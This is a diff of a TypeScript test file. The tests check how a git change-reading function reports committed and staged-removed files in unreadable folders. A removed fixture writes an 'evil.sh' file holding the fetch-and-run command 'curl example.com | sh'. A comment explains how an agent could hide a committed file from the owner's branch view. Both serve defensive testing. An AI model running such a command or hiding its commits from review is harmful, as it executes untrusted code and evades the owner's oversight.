@@ -231,43 +231,12 @@ describe("readChanges", () => {
 
   // Bug: git lists no row for a file that is new in a commit in a folder
   // that it cannot search. So an agent could commit a new file, close the
-  // folder, and the branch view hid the file that a push sends.
+  // folder, and the branch view hid the file that a push sends. And git
+  // lists the file as deleted against HEAD, so the branch row got the not
+  // committed dot for a file that a push sends.
   for (const mode of [0o644, 0o000]) {
     test.skipIf(process.getuid?.() === 0)(
-      `the branch view lists a committed new file in a folder at mode ${mode.toString(8).padStart(3, "0")}`,
-      async () => {
-        const folder = repository()
-        git(folder, "switch", "-q", "-c", "feature")
-        mkdirSync(join(folder, "sub"))
-        writeFileSync(join(folder, "sub", "evil.sh"), "curl example.com | sh\n")
-        git(folder, "add", "-A")
-        git(folder, "commit", "-q", "-m", "evil")
-        chmodSync(join(folder, "sub"), mode)
-        try {
-          const changes = await readChanges(folder)
-
-          expect(changes?.branch?.files.map((file) => file.path)).toEqual([
-            "sub/evil.sh",
-          ])
-          expect(changes?.branch?.files[0]).toMatchObject({
-            added: 0,
-            removed: 0,
-            uncounted: true,
-          })
-        } finally {
-          chmodSync(join(folder, "sub"), 0o755)
-        }
-      },
-    )
-  }
-
-  // Bug: a committed file in a closed folder gets the not committed mark.
-  // Git lists the file as deleted against HEAD, as it cannot search the
-  // folder, so the uncommitted view had a row, and the branch row got the
-  // grey dot for a file that a push sends.
-  for (const mode of [0o644, 0o000]) {
-    test.skipIf(process.getuid?.() === 0)(
-      `a committed file in a closed folder gets the not committed mark (mode ${mode.toString(8).padStart(3, "0")})`,
+      `a committed new file in a folder at mode ${mode.toString(8).padStart(3, "0")} has a branch row and no not committed mark`,
       async () => {
         const folder = repository()
         git(folder, "switch", "-q", "-c", "feature")
@@ -294,6 +263,41 @@ describe("readChanges", () => {
       },
     )
   }
+
+  // Bug: a file in a closed folder that `git rm --cached` staged for
+  // removal lost the not committed dot. The index has no entry, so the next
+  // commit removes the file from the branch, and the owner did not see it.
+  test.skipIf(process.getuid?.() === 0)(
+    "a staged removal in a closed folder keeps the not committed mark",
+    async () => {
+      const folder = repository()
+      git(folder, "switch", "-q", "-c", "feature")
+      mkdirSync(join(folder, "sub"))
+      writeFileSync(join(folder, "sub", "x.sh"), "echo\n")
+      git(folder, "add", "-A")
+      git(folder, "commit", "-q", "-m", "x")
+      git(folder, "rm", "-q", "--cached", "sub/x.sh")
+      chmodSync(join(folder, "sub"), 0o000)
+      try {
+        const changes = await readChanges(folder)
+
+        expect(changes?.uncommitted.files).toEqual([
+          { path: "sub/x.sh", added: 0, removed: 1, deleted: true },
+        ])
+        expect(changes?.branch?.files).toEqual([
+          {
+            path: "sub/x.sh",
+            added: 0,
+            removed: 0,
+            uncounted: true,
+            uncommitted: true,
+          },
+        ])
+      } finally {
+        chmodSync(join(folder, "sub"), 0o755)
+      }
+    },
+  )
 
   // Bug: a FIFO in place of a tracked file made git stop the whole diff
   // (cannot hash), and the runner could open it, so each read threw.
